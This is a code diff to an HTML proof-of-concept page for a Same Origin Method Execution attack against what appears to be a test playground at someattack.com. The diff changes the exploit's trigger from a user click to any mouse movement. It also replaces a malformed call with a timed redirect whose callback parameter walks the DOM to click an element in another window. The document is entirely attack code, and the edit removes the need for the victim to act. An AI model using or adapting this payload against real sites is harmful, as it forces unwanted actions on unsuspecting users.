@@ -8,16 +8,16 @@
 		var anchor = document.createElement('a');
 		anchor.innerText = "Click to Exploit";
 		anchor.href = "#SOMEstep1";
-		anchor.onclick = function() {
+		window.onmousemove = function() {
 			window.open("#SOMEstep1");
 			location.replace("https://someattack.com/Playground/");
 		};
 		document.getElementById('popuplink').appendChild(anchor);
 	}
 	else {
-    opener.onload()(function() {
+    setTimeout(function() {
 			location.replace('https://someattack.com/Playground/ColorPicker?&callback=document.lastElementChild.lastElementChild.firstElementChild.lastElementChild.lastElementChild.lastElementChild.firstElementChild.firstElementChild.click');
-		});
-	}
+		}, 3000);
+  }
 	</script>
 </html>
